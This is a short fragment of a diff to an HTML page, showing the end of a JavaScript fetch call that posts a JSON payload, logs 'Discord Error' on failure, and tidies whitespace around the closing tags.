+    body: JSON.stringify(payload)
+  }).catch(err => console.error("Discord Error:", err));
+}
 </script>
-                
-</script>
+
 </body>
-          </html>
+  </html>
